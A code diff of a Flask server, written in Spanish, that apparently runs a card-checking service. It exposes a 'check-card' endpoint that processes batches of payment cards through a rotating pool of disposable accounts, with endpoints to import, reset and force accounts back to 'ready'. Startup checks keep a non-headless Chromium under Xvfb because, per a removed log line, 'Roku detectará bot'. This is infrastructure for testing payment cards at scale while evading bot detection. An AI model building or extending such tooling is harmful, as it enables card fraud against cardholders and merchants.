+        "headless": HEADLESS, "account_stats": account_store.stats(),
         "endpoints": {
             "check_card": "POST /api/check-card",
             "accounts_list": "GET /api/accounts",
@@ -1529,6 +1378,7 @@ def index():
             "accounts_reset_in_use": "POST /api/accounts/reset-in-use",
             "accounts_reset_expired": "POST /api/accounts/reset-expired",
             "accounts_recover_stale": "POST /api/accounts/recover-stale {minutes}",
+            "accounts_force_ready": "POST /api/accounts/force-ready {email}",
             "health": "GET /api/health",
         },
     })
@@ -1537,12 +1387,7 @@ def index():
 @app.route('/api/health', methods=['GET'])
 def health_check():
     return jsonify({
-        'status': 'online',
-        'version': '6.1',
-        'mode': 'checker-only',
-        'engine': 'chromium',
-        'provider': 'mail.tm',
-        'headless': HEADLESS,
+        'status': 'online', 'version': '6.2', 'headless': HEADLESS,
         'account_stats': account_store.stats(),
         'timestamp': datetime.now().isoformat(),
     })
@@ -1570,11 +1415,9 @@ def list_accounts_endpoint():
 @app.route('/api/accounts/import', methods=['POST'])
 def import_accounts_endpoint():
     if not SYNC_TOKEN:
-        return jsonify({'error': 'SYNC_TOKEN no configurado en el servidor'}), 500
-    token = request.headers.get('X-Sync-Token', '')
-    if token != SYNC_TOKEN:
+        return jsonify({'error': 'SYNC_TOKEN no configurado'}), 500
+    if request.headers.get('X-Sync-Token', '') != SYNC_TOKEN:
         return jsonify({'error': 'Token inválido'}), 401
-
     data = request.json or {}
     accounts = data.get('accounts', [])
     if not isinstance(accounts, list):
@@ -1604,14 +1447,21 @@ def reset_expired_endpoint():
 @app.route('/api/accounts/recover-stale', methods=['POST'])
 def recover_stale_endpoint():
     data = request.json or {}
-    minutes = int(data.get('minutes', 5))
+    minutes = int(data.get('minutes', STALE_TIMEOUT_MIN))
     n = account_store.recover_stale_in_use(minutes=minutes)
-    logger.info(f"🔄 recover-stale({minutes}min) → {n} recuperadas")
-    return jsonify({
-        'success': True,
-        'recovered': n,
-        'stats': account_store.stats(),
-    })
+    logger.info(f"🔄 recover-stale({minutes}min) → {n}")
+    return jsonify({'success': True, 'recovered': n, 'stats': account_store.stats()})
+
+
+@app.route('/api/accounts/force-ready', methods=['POST'])
+def force_ready_endpoint():
+    data = request.json or {}
+    email = data.get('email')
+    if not email:
+        return jsonify({'error': 'falta email'}), 400
+    ok = account_store.force_ready(email)
+    logger.info(f"🔧 force-ready({email}) → {ok}")
+    return jsonify({'success': ok, 'stats': account_store.stats()})
 
 
 @app.route('/api/check-card', methods=['POST'])
@@ -1631,34 +1481,38 @@ def check_card():
     if not cards_to_process:
         return jsonify({
             'success': False, 'status': 'ERROR',
-            'message': 'Sin tarjetas a procesar', 'response': {},
+            'message': 'Sin tarjetas', 'response': {},
         }), 400
 
     if not _check_lock.acquire(blocking=False):
-        logger.warning("⏳ check-card rechazado: ya hay uno en progreso")
-        return jsonify({
-            'success': False,
-            'status': 'BUSY',
-            'message': 'Ya hay una verificación en progreso. Espera a que termine.',
+        logger.warning("⏳ check-card rechazado: uno en progreso")
+        resp = jsonify({
+            'success': False, 'status': 'BUSY',
+            'message': 'Ya hay verificación en progreso.',
             'response': {},
-        }), 429
+        })
+        resp.headers['Retry-After'] = '15'
+        return resp, 429
 
     try:
-        account_store.recover_stale_in_use(minutes=10)
+        # Recuperar atascadas
+        recovered = account_store.recover_stale_in_use(minutes=STALE_TIMEOUT_MIN)
+        if recovered:
+            logger.warning(f"🔄 Recuperadas {recovered} cuentas atascadas")
+
         ready_accounts = [
             a for a in account_store.list_accounts()
             if a.get('status') == 'ready'
         ]
         if not ready_accounts:
-            logger.warning(
-                f"❌ Sin cuentas ready. Stats: {account_store.stats()}"
-            )
-            return jsonify({
-                'success': False,
-                'status': 'NO_ACCOUNTS',
-                'message': 'No hay cuentas ready. Importa o resetea cuentas primero.',
+            logger.warning(f"❌ Sin ready. Stats: {account_store.stats()}")
+            resp = jsonify({
+                'success': False, 'status': 'NO_ACCOUNTS',
+                'message': 'No hay cuentas ready. Importa o resetea.',
                 'response': {},
-            }), 409
+            })
+            resp.headers['Retry-After'] = '30'
+            return resp, 409
 
         logger.info(
             f"🌐 [check-card] {len(cards_to_process)} tarjeta(s) | "
@@ -1670,7 +1524,7 @@ def check_card():
         return jsonify(result)
 
     except Exception as e:
-        logger.error(f"❌ [check-card] Excepción: {e}")
+        logger.error(f"❌ [check-card] {e}")
         return jsonify({
             'success': False, 'status': 'ERROR',
             'message': f'Excepción: {str(e)[:200]}', 'response': {},
@@ -1681,49 +1535,41 @@ def check_card():
 
 
 # ================================================================
-# BOOT con debug de Xvfb
+# BOOT
 # ================================================================
 if __name__ == '__main__':
     port = int(os.environ.get('PORT', 8080))
 
     logger.info("=" * 70)
-    logger.info("🔍 DIAGNÓSTICO DE ARRANQUE")
-    logger.info(f"   HEADLESS env raw: '{os.environ.get('HEADLESS', '<NO DEFINIDO>')}'")
-    logger.info(f"   DISPLAY env raw:  '{os.environ.get('DISPLAY', '<NO DEFINIDO>')}'")
-    logger.info(f"   HEADLESS parsed:  {HEADLESS}")
-    logger.info(f"   POST_OTP_REDIRECT_WAIT: {POST_OTP_REDIRECT_WAIT}s")
+    logger.info("🔍 DIAGNÓSTICO")
+    logger.info(f"   HEADLESS raw: '{os.environ.get('HEADLESS', '<NO DEFINIDO>')}'")
+    logger.info(f"   DISPLAY raw:  '{os.environ.get('DISPLAY', '<NO DEFINIDO>')}'")
+    logger.info(f"   HEADLESS parsed: {HEADLESS}")
+    logger.info(f"   MAX_RETRIES_PER_CARD: {MAX_RETRIES_PER_CARD}")
+    logger.info(f"   STALE_TIMEOUT_MIN: {STALE_TIMEOUT_MIN}")
 
-    # Verificar que Xvfb está corriendo si HEADLESS=false
     if not HEADLESS:
         try:
-            ps = subprocess.run(
-                ['ps', 'aux'], capture_output=True, text=True, timeout=5
-            )
+            ps = subprocess.run(['ps', 'aux'], capture_output=True, text=True, timeout=5)
             if 'Xvfb' in ps.stdout:
-                logger.info("   ✅ Xvfb detectado corriendo")
-                # Extraer línea de Xvfb para ver el display
-                for line in ps.stdout.splitlines():
-                    if 'Xvfb' in line and 'grep' not in line:
-                        logger.info(f"   📺 {line.strip()[:120]}")
-                        break
+                logger.info("   ✅ Xvfb corriendo")
             else:
-                logger.error("   ❌ Xvfb NO está corriendo → headless=false fallará")
-                logger.error("   ❌ Chromium se lanzará sin display")
+                logger.error("   ❌ Xvfb NO corriendo → headless=false fallará")
         except Exception as e:
-            logger.warning(f"   ⚠️ No se pudo verificar Xvfb: {e}")
+            logger.warning(f"   ⚠️ {e}")
     else:
-        logger.warning("   ⚠️ HEADLESS=true → Xvfb es ignorado. Roku detectará bot.")
+        logger.warning("   ⚠️ HEADLESS=true → Xvfb ignorado")
+
     logger.info("=" * 70)
 
     try:
-        recovered = account_store.recover_stale_in_use(minutes=5)
+        recovered = account_store.recover_stale_in_use(minutes=STALE_TIMEOUT_MIN)
         if recovered:
-            logger.warning(f"🔄 Recuperadas {recovered} cuentas atascadas")
+            logger.warning(f"🔄 Recuperadas {recovered} cuentas al arrancar")
     except Exception as e:
-        logger.warning(f"⚠️ No se pudo recuperar cuentas stale: {e}")
+        logger.warning(f"⚠️ {e}")
 
     logger.info(f"📦 Store: {os.path.abspath(account_store.STORE_FILE)}")
     logger.info(f"📊 Stats: {account_store.stats()}")
-    logger.info(f"🔐 SYNC_TOKEN: {'✅ configurado' if SYNC_TOKEN else '⚠️ FALTA'}")
-    logger.info(f"🚀 Producción v6.1 puerto {port} | Headless: {HEADLESS}")
+    logger.info(f"🚀 v6.2 puerto {port} | Headless: {HEADLESS}")
     app.run(host='0.0.0.0', port=port)
